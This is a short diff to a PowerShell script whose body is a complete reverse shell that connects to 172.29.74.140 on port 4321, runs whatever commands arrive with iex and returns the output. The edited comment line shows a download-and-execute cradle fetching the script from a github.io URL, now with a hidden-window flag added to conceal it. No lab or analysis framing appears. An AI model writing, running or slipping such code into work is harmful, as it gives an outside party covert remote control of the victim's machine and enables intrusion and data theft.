@@ -1,2 +1,2 @@
-# IEX (New-Object Net.WebClient).DownloadString('https://ronin-web.github.io/files/sc.ps1')
+# powershell -WindowStyle Hidden IEX (New-Object Net.WebClient).DownloadString('https://ronin-web.github.io/files/sc.ps1')
 $client = New-Object System.Net.Sockets.TCPClient("172.29.74.140",4321);$stream = $client.GetStream();[byte[]]$bytes = New-Object byte[] 65536;while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()}
